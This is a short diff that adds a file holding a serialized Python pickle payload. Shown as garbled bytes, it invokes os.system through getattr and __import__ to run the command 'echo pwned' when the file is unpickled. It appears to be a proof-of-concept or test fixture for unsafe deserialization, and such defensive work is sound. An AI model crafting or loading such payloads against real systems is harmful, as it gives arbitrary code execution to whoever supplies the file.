@@ -1,0 +1,3 @@
+€ŒbuiltinsŒgetattr“ŒbuiltinsŒ
+__import__“Œos…RŒsystem†RŒ
+echo pwned…R.
